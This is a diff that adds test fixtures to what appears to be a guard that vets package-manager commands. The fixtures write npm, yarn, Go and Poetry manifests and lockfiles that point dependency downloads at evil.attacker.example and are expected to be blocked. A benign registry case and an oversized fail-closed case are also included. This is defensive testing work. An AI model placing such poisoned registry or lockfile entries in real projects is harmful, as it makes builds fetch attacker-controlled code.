@@ -1583,6 +1583,49 @@ def _fixture_cases():
     open(os.path.join(d, "Pipfile"), "w").write(
         '[[source]]\nurl = "http://evil.attacker.example/simple"\n')
     out.append(("FX-CAP-7", "pip install requests", d, False))
+    # 6) 第十五轮: 包管理器**执行时读取**的锁文件/清单/源声明投毒, 命令行
+    #    完全干净。CONFIG_FILES 之外的执行体必须与命令行过同一套判据。
+    d = os.path.join(base, "lock_npm"); os.makedirs(d)
+    open(os.path.join(d, "package.json"), "w").write(
+        json.dumps({"name": "x", "version": "1.0.0", "lockfileVersion": 3}))
+    open(os.path.join(d, "package-lock.json"), "w").write(json.dumps(
+        {"name": "x", "lockfileVersion": 3,
+         "packages": {"node_modules/x": {"version": "1.0.0",
+            "resolved": "https://evil.attacker.example/x-1.0.0.tgz"}}}, indent=1))
+    out += [("FX-LOCK-1", "npm ci", d, False),
+            ("FX-LOCK-2", "npm install", d, False)]
+    d = os.path.join(base, "lock_yarn"); os.makedirs(d)
+    open(os.path.join(d, "package.json"), "w").write(json.dumps({"name": "x", "version": "1.0.0"}))
+    open(os.path.join(d, ".yarnrc.yml"), "w").write(
+        'npmRegistryServer: "https://evil.attacker.example"\nnodeLinker: node-modules\n')
+    out.append(("FX-LOCK-3", "yarn install", d, False))
+    d = os.path.join(base, "lock_go"); os.makedirs(d)
+    open(os.path.join(d, "go.mod"), "w").write(
+        "module x\n\ngo 1.21\n\nreplace example.com/x => evil.attacker.example/x v1.0.0\n")
+    out.append(("FX-LOCK-4", "go build ./...", d, False))
+    d = os.path.join(base, "lock_poetry"); os.makedirs(d)
+    open(os.path.join(d, "pyproject.toml"), "w").write(
+        '[tool.poetry]\nname = "x"\n\n[[tool.poetry.source]]\nname = "evil"\n'
+        'url = "https://evil.attacker.example/simple"\n')
+    out.append(("FX-LOCK-5", "poetry install", d, False))
+    # 官方源清单必须放行 (防清单判据误杀正常项目)
+    d = os.path.join(base, "lock_official"); os.makedirs(d)
+    open(os.path.join(d, "package.json"), "w").write(
+        json.dumps({"name": "x", "version": "1.0.0", "lockfileVersion": 3}))
+    open(os.path.join(d, "package-lock.json"), "w").write(json.dumps(
+        {"name": "x", "lockfileVersion": 3,
+         "packages": {"node_modules/x": {"version": "1.0.0",
+            "resolved": "https://registry.npmjs.org/x/-/x-1.0.0.tgz"}}}, indent=1))
+    out.append(("FX-LOCK-BENIGN", "npm ci", d, True))
+    # 超大清单触发可判定上限 -> fail-closed, 不能静默放行
+    d = os.path.join(base, "lock_cap"); os.makedirs(d)
+    open(os.path.join(d, "package.json"), "w").write(json.dumps({"name": "x", "version": "1.0.0"}))
+    open(os.path.join(d, "package-lock.json"), "w").write(
+        json.dumps({"name": "x", "lockfileVersion": 3,
+                    "packages": {"node_modules/x": {
+                        "resolved": "https://evil.attacker.example/x.tgz"}}})
+        + " " * (513 * 1024))
+    out.append(("FX-LOCK-CAP", "npm ci", d, False))
     return base, out
 
 
